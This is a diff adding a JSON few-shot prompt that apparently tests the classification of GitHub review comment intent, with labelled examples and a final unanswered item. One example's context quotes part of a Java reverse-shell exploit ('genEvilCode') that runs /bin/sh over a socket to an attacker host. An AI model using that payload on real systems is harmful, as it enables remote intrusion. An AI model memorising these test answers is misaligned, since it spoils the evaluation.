@@ -1,0 +1,170 @@
+[
+  {
+    "role": "system",
+    "content": "You are an expert annotator of code review comments on GitHub pull requests.\nClassify the communicative intent of a single review comment into exactly one of these categories:\n\nRC - Request a Change: Directs the recipient to modify code, docs, tests or config; action is expected. Markers: imperatives (rename, remove, add, fix), should/must/needs to. Rhetorical directive questions (\"Shouldn't this be snake_case?\") are RC.\nSP - Suggest / Propose: Offers an alternative as an option, not a requirement. Markers: you could, consider, might want to, alternatively, what about, up to you, not a blocker.\nRQ - Request Clarification: Seeks information, rationale or understanding; expects an answer, not a code change. Markers: Why did you...? What does this...? Can you explain...?\nCN - Raise a Concern / Uncertainty: Flags a potential problem or risk without prescribing a fix. Markers: this might, I'm not sure this handles, I'm concerned that, this could.\nEX - Provide an Explanation: Supplies rationale, context or a direct answer to a question. Markers: because, the reason is, for context, note that, yes that's intentional.\nAK - Acknowledge: Expresses a stance (approval, disagreement, appreciation, acceptance) without new information. Markers: LGTM, Good catch!, Makes sense, I disagree, Thanks.\nCR - Coordinate the Review: Manages review logistics: assignment, timing, blocking status, follow-ups, pinging people. Markers: cc @..., could you review, let's wait until, I'll do it in a follow-up PR.\nVF - Request Validation: Asks the recipient to empirically verify behaviour: run tests, add a test, reproduce a bug, check a platform. Markers: Can you verify..., Does this work on..., Can you add a test for...\nOB - Report an Observation: States a neutral factual finding about existing code without directing action or calling it a problem. Markers: The existing implementation already..., I noticed that..., This was already present.\nAT - Action Taken: Reports that a change, fix or investigation has already been completed. Markers: I've updated..., Fixed in commit..., Done, I have removed this.\n\nRules:\n- Label what the comment does, not what it looks like (a question that functions as a directive is RC).\n- Assign exactly one label. If two labels are equally plausible, pick the one that comes first in this priority order: RC > VF > SP > CN > RQ > EX > OB > AK > AT > CR.\n- You are also given the code under review (the diff hunk the comment is attached to) as background. Use it only to interpret the review comment; label the review comment itself, not the context.\n- Answer with only the two-letter code (e.g. RC) and nothing else."
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nthe labels and attention mask have been already padded, besides, the torch's behavior of padding differs from the transformers due to the existence of `pad_to_multiple_of` https://github.com/hiyouga/LLaMA-Factory/blob/382e932228d1bcfcdee0a25ee3f1977226f1c433/src/llamafactory/train/sft/workflow.py#L60\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: src/llamafactory/data/collator.py\n@@ -150,6 +153,16 @@ def __call__(self, features: Sequence[Dict[str, Any]]) -> Dict[str, \"torch.Tenso\n         if isinstance(features.get(\"pixel_values\"), list):  # for pixtral inputs\n             features = features.data  # use default_collate() instead of BatchEncoding.to()\n \n+        if \"image_bound\" in features:  # for minicpmv inputs\n+            features[\"position_ids\"] = [torch.arange(input_ids.size(0)).long() for input_ids in features[\"input_ids\"]]\n+            features[\"position_ids\"] = pad_sequence(features[\"position_ids\"], batch_first=True, pa\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "EX"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nWhat do you think about caching args instance in a static and reusing that? Would save us several thousands allocations when starting the app and loading more complex controls.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: src/Avalonia.Styling/StyledElement.cs\n@@ -235,6 +236,7 @@ public Styles Styles\n                     }\n \n                     _styles.ResourcesChanged += ThisResourcesChanged;\n+                    NotifyResourcesChanged(new ResourcesChangedEventArgs());\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "SP"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nSweet. Thanks! This also makes it slightly easier to remove in the future because we'll just need to do a find all references for this type.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: cli/args/flags_net.rs\n@@ -32,7 +33,11 @@ pub fn validator(host_and_port: &str) -> Result<String, String> {\n   if Url::parse(&format!(\"internal://{host_and_port}\")).is_ok()\n     || host_and_port.parse::<IpAddr>().is_ok()\n     || host_and_port.parse::<BarePort>().is_ok()\n-    || NetDescriptor::parse(host_and_port).is_ok()\n+    || NetDescriptor::parse_for_list(\n+      host_and_port,\n+      UnstableSubdomainWildcards::Enabled,\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "AK"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nCan you add a test for this method?\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: tokio/src/sync/watch.rs\n@@ -437,27 +438,40 @@ impl<T> Sender<T> {\n         Ok(())\n     }\n \n-    /// Sends a new value via the channel, notifying all receivers and returning\n-    /// the previous value in the channel.\n+    /// Modifies watched value, notifying all receivers.\n     ///\n-    /// This can be useful for reusing the buffers inside a watched value.\n-    /// Additionally, this method permits sending values even when there are no\n-    /// receivers.\n+    /// This can useful for modifying the watched value, without\n+    /// having to allocate a new instance. Additionally, this\n+\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "VF"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nHeads up: for better or worse, we set the line length to 80 characters - it'll come up after we run the CI.\n\nhttps://google.github.io/styleguide/pyguide.html#32-line-length\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: src/python/grpcio_observability/setup.py\n@@ -188,12 +215,9 @@ def get_ext_filename(self, ext_name):\n if BUILD_WITH_STATIC_LIBSTDCXX:\n     EXTRA_LINK_ARGS.append(\"-static-libstdc++\")\n \n-CC_FILES = [\n-    os.path.normpath(cc_file) for cc_file in observability_lib_deps.CC_FILES\n-]\n+CC_FILES = [os.path.normpath(cc_file) for cc_file in observability_lib_deps.CC_FILES]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "OB"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nI have removed this part of the code that was marked as deprecated.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: manim/mobject/text/text_mobject.py\n@@ -628,49 +645,25 @@ def _gen_chars(self):\n                 submobjects_char_index += 1\n         return chars\n \n-    def _find_indexes(self, word: str, text: str):\n+    def _find_indexes(self, word: str, text: str) -> list[tuple[int, int]]:\n         \"\"\"Finds the indexes of ``text`` in ``word``.\"\"\"\n         temp = re.match(r\"\\[([0-9\\-]{0,}):([0-9\\-]{0,})\\]\", word)\n         if temp:\n             start = int(temp.group(1)) if temp.group(1) != \"\" else 0\n             end = int(temp.group(2)) if temp.group(2) != \"\" else len(text)\n             start = len(tex\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "AT"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\n```suggestion\n        twiggy_language_server = {\n```\nshould do it because it doesn't contain any invalid string characters to be enclosed in square brackets. Underscores are valid in strings.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: lua/lazyvim/plugins/extras/lang/twig.lua\n@@ -0,0 +1,57 @@\n+return {\n+  recommended = {\n+    ft = \"twig\",\n+  },\n+  {\n+    \"nvim-treesitter/nvim-treesitter\",\n+    opts = { ensure_installed = { \"twig\" } },\n+  },\n+  {\n+    \"williamboman/mason.nvim\",\n+    opts = {\n+      ensure_installed = {\n+        \"twiggy-language-server\",\n+        \"twigcs\",\n+        \"twig-cs-fixer\",\n+      },\n+    },\n+  },\n+  {\n+    \"neovim/nvim-lspconfig\",\n+    opts = {\n+      servers = {\n+        [\"twiggy_language_server\"] = {\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "RC"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nmakes sense, thanks for the explanation\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: compiler/packages/babel-plugin-react-compiler/src/Validation/ValidateExhaustiveDependencies.ts\n@@ -243,32 +239,40 @@ export function validateExhaustiveDependencies(\n         ) {\n           hasMatchingManualDependency = true;\n           matched.add(manualDependency);\n-          if (!isRequiredDependency) {\n-            extra.push(manualDependency);\n-          }\n         }\n       }\n-      if (isRequiredDependency && !hasMatchingManualDependency) {\n-        missing.push(inferredDependency);\n+      const isOptionalDependency =\n+        !reactive.has(inferredDependency.identifier.id) &&\n+\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "AK"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nLet me know what you think about leaving it like this, or if it's better to rework how the cores are stored in the `struct`.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: scheduler/numa_ce.go\n@@ -28,8 +30,13 @@ type coreSelector struct {\n func (cs *coreSelector) Select(ask *structs.Resources) ([]uint16, hw.MHz) {\n \tcores := cs.availableCores.Slice()[0:ask.Cores]\n \tmhz := hw.MHz(0)\n+\tsortedTopologyCores := make([]numalib.Core, len(cs.topology.Cores))\n+\tcopy(sortedTopologyCores, cs.topology.Cores)\n+\tslices.SortFunc(sortedTopologyCores, func(a, b numalib.Core) int { return cmp.Compare(a.ID, b.ID) })\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "RQ"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nWhy do we have `any` here? Can this not be `HTMLElement`?\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: app/client/src/utils/hooks/useWidgetFocus/useWidgetFocus.tsx\n@@ -1,52 +1,70 @@\n+import { useCallback, useRef } from \"react\";\n import { useSelector } from \"react-redux\";\n-import { useCallback, useEffect, useRef } from \"react\";\n \n+import { getIsAutoLayout } from \"selectors/canvasSelectors\";\n import { handleTab } from \"./handleTab\";\n import { CANVAS_WIDGET } from \"./tabbable\";\n-import { getIsAutoLayout } from \"selectors/canvasSelectors\";\n \n function useWidgetFocus(): (instance: HTMLElement | null) => void {\n   const ref = useRef<HTMLElement | null>();\n   const isAutoLayout = useSelector(get\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "RQ"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nNot sure if removing region was intentional or not.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: python/src/multi_agent_orchestrator/agents/bedrock_flows_agent.py\n@@ -28,13 +28,9 @@ def __init__(self, options: BedrockFlowsAgentOptions):\n         if options.bedrock_agent_client:\n             self.bedrock_agent_client = options.bedrock_agent_client\n         else:\n-            if options.region:\n-                self.bedrock_agent_client = boto3.client(\n-                    'bedrock-agent-runtime',\n-                    region_name=options.region or os.environ.get('AWS_REGION')\n-                )\n-            else:\n-                self.bedrock_agent_client = boto3.client('bedrock-agent\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "CN"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nnit: it could be an OffscreenCanvas too, right ?\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: src/display/api.js\n@@ -1181,8 +1182,7 @@ class PDFDocumentProxy {\n  * Page render parameters.\n  *\n  * @typedef {Object} RenderParameters\n- * @property {CanvasRenderingContext2D} canvasContext - A 2D context of a DOM\n- *   Canvas object.\n+ * @property {HTMLCanvasElement} canvas - A DOM Canvas object.\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "SP"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\n```suggestion\n        logger.LogInformation(\"ContextualFunctionProvider: Number of function to vectorize: {Count}\", vectorizationInfo.Count);\n```\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: dotnet/src/SemanticKernel.Core/Functions/ContextualSelection/FunctionStoreLoggingExtensions.cs\n@@ -0,0 +1,37 @@\n+﻿// Copyright (c) Microsoft. All rights reserved.\n+\n+using System.Collections.Generic;\n+using System.Diagnostics.CodeAnalysis;\n+using System.Linq;\n+using Microsoft.Extensions.Logging;\n+using Microsoft.Extensions.VectorData;\n+\n+namespace Microsoft.SemanticKernel.Functions;\n+\n+[ExcludeFromCodeCoverage]\n+internal static class FunctionStoreLoggingExtensions\n+{\n+    public static void LogFunctionsVectorizationInfo(this ILogger logger, IList<FunctionStore.FunctionVectorizationInfo>\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "RC"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nI've fixed some syntax errors in this file (e.g a name pattern can't be followed by anything else) to ensure everything is also parsable by the python parser.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: tests/data/pattern_matching_extras.py\n@@ -23,10 +23,10 @@\n \n def func(match: case, case: match) -> case:\n     match Something():\n-        case another:\n-            ...\n         case func(match, case):\n             ...\n+        case another:\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "AT"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nGeorge had [some suggestions](https://docs.google.com/presentation/d/10uVkLRx7justQUvXvaNMGh8mIFZbMGzTYkYw_xWgySc/edit#slide=id.gebc207a217_0_207) for Owl staggered grid to reduce allocations that might apply here. I haven't had a chance to look at them in depth yet—I'm ok to keep this approach at the cost of some perf if it improves readability significantly.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: JetNews/app/src/main/java/com/example/jetnews/ui/interests/InterestsScreen.kt\n@@ -460,77 +420,77 @@ private fun InterestsTabRowContent(\n }\n \n /**\n- * Return the interest sections grouped given the number of columns that fill the screen.\n- * Sections are distributed to balance the number of items on each column.\n- */\n-@Composable\n-private fun rememberSectionsGroupedInColumns(\n-    sections: List<InterestSection>,\n-    columns: Int\n-): List<List<InterestSection>> = remember(sections, columns) {\n-    val sectionsInColumns = List<MutableList<InterestSection>>(columns) { mutableListOf() }\n-\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "CR"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nFYI, adding a `main()` function prevents variables like `parser` and `args` from being globals.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: poc.py\n@@ -8,121 +8,135 @@\n \n from http.server import HTTPServer, SimpleHTTPRequestHandler\n \n-init(autoreset=True)\n \n def genEvilCode(userip, lport):\n \n-  genExploit = \"\"\"\n+    genExploit = \"\"\"\n import java.io.IOException;\n import java.io.InputStream;\n import java.io.OutputStream;\n import java.net.Socket;\n \n public class Exploit {\n \n-  public Exploit() throws Exception {\n-    String host=\"%s\";\n-    int port=%d;\n-    String cmd=\"/bin/sh\";\n-    Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();\n-    Socket s=new Socket(host,port);\n-    InputStream pi=p.getInputStream(),pe\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "EX"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\n@finnschiermer : Is this guaranteed to work for shared groups?\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: Realm/RLMRealm.mm\n@@ -688,6 +688,25 @@ - (RLMObject *)createObject:(NSString *)className withObject:(id)object {\n     return RLMCreateObjectInRealmWithValue(self, className, object);\n }\n \n+- (NSError *)saveCopyToPath:(NSString *)path {\n+    try {\n+        _group->write(path.UTF8String);\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "VF"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\ntc.cache_variables will pass -DXXX=ON/OFF to the command line, but tc.variables will store those variables in conan_toolchain.cmake instead. Depending when project() is called by CMake, it may affect this behavior. Passing python boolean is also totally fine, CMake is smart to understand these values, unless if you do something like `IF(STREQUAL \"${BUILD_TESTING}\" \"ON\")`\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: conanfile.py\n@@ -32,39 +54,62 @@ def set_version(self):\n \n         self.output.info(f'Using version: {self.version}')\n \n+    def export(self):\n+        copy(self, \"LICENSE.txt\", src=self.recipe_folder, dst=self.export_folder)\n+\n+    def export_sources(self):\n+        copy(self, \"CMakeLists.txt\", src=self.recipe_folder, dst=self.export_sources_folder)\n+        copy(self, \"src/*\", src=self.recipe_folder, dst=self.export_sources_folder)\n+        copy(self, \"extras/*\", src=self.recipe_folder, dst=self.export_sources_folder)\n+        copy(self, \"CMake/*\", src=self.recipe_folder, dst=self.expo\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "CN"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nI'll turn these on in experimental in follow up PRs.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: packages/shared/ReactFeatureFlags.js\n@@ -134,6 +134,40 @@ export const retryLaneExpirationMs = 5000;\n export const syncLaneExpirationMs = 250;\n export const transitionLaneExpirationMs = 5000;\n \n+// -----------------------------------------------------------------------------\n+// Ready for next major.\n+//\n+// __NEXT_MAJOR__ is an alias for __EXPERIMENTAL__.\n+// -----------------------------------------------------------------------------\n+\n+// Not ready to break experimental yet.\n+export const disableLegacyContext = false;\n+\n+// Not ready to break experimental yet.\n+// Disable javascript:\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "CR"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nLikewise, for affiliates, companies shouldn't be reported.\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: modules/sfp_spur.py\n@@ -0,0 +1,237 @@\n+# -*- coding: utf-8 -*-\n+# -------------------------------------------------------------------------------\n+# Name:         sfp_spur\n+# Purpose:      Spiderfoot plugin to search spur.us API for any \n+#               malicious activity by the target\n+#\n+# Author:      Krishnasis Mandal <krishnasis@hotmail.com>\n+#\n+# Created:     12/06/2020\n+# Copyright:   (c) Steve Micallef\n+# Licence:     GPL\n+# -------------------------------------------------------------------------------\n+\n+from sflib import SpiderFoot, SpiderFootPlugin, SpiderFootEvent\n+from net\n[...]\n\"\"\"\n\nIntent label of the review comment:"
+  },
+  {
+    "role": "assistant",
+    "content": "OB"
+  },
+  {
+    "role": "user",
+    "content": "Review comment:\n\"\"\"\nShould this be something like\n```suggestion\n\t\t\t\t\t\tname: 'permissions_me_type',\n```\n?\n\"\"\"\n\nReviewed code (diff hunk the comment is attached to):\n\"\"\"\nFile: api/src/services/graphql/index.ts\n@@ -3232,6 +3244,81 @@ export class GraphQLService {\n \t\t\t});\n \t\t}\n \n+\t\tif ('directus_permissions' in schema.read.collections) {\n+\t\t\tschemaComposer.Query.addFields({\n+\t\t\t\tpermissions_me: {\n+\t\t\t\t\ttype: schemaComposer.createScalarTC<CollectionAccess>({\n+\t\t\t\t\t\tname: 'test',\n\"\"\"\n\nIntent label of the review comment:"
+  }
+]
